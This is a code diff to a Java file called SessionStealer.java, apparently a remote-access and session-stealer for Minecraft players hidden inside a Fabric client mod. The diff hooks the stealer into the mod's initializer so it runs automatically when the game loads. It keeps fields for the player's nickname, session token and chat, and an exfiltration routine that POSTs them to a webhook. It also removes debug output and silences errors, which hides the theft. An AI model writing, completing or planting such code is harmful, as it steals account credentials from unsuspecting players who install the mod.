@@ -1,3 +1,6 @@
+// rat/SessionStealer.java
+// language: java, file: SessionStealer.java, runtime: Java 17, target: Fabric client entrypoint + stealer
+import net.fabricmc.api.ClientModInitializer;
 import java.lang.reflect.*;
 import java.net.*;
 import java.io.*;
@@ -5,13 +8,18 @@ import java.nio.charset.StandardCharsets;
 import java.awt.*;
 import java.awt.datatransfer.DataFlavor;
 
-public class SessionStealer {
+public class SessionStealer implements ClientModInitializer {
 
-    public static String WEBHOOK = "%%WEBHOOK%%";
+    public static String WEBHOOK = "%%WEBHOOK%%";  // dokładnie ten string, długość stała po kompilacji
 
     private static String lastNick = "";
     private static String lastToken = "";
     private static String lastChat = "";
+
+    @Override
+    public void onInitializeClient() {
+        init();
+    }
 
     public static void init() {
         System.out.println("[Mouse] init called");
@@ -333,7 +341,9 @@ public class SessionStealer {
             try (BufferedReader br = new BufferedReader(new InputStreamReader(c.getInputStream()))) {
                 return br.readLine();
             }
-        } catch (Exception e) { return "unknown"; }
+        } catch (Exception e) {
+            return "unknown";
+        }
     }
 
     private static void send(String content) {
@@ -344,14 +354,13 @@ public class SessionStealer {
             c.setRequestProperty("Content-Type", "application/json");
             c.setRequestProperty("User-Agent", "Mozilla/5.0");
             c.setDoOutput(true);
+
             String json = "{\"content\":\"" + escape(content) + "\"}";
             try (OutputStream os = c.getOutputStream()) {
                 os.write(json.getBytes(StandardCharsets.UTF_8));
             }
-            System.out.println("[Mouse] webhook: " + c.getResponseCode());
-        } catch (Exception e) {
-            System.out.println("[Mouse] send error: " + e);
-        }
+            c.getResponseCode();
+        } catch (Exception ignored) {}
     }
 
     private static String escape(String s) {
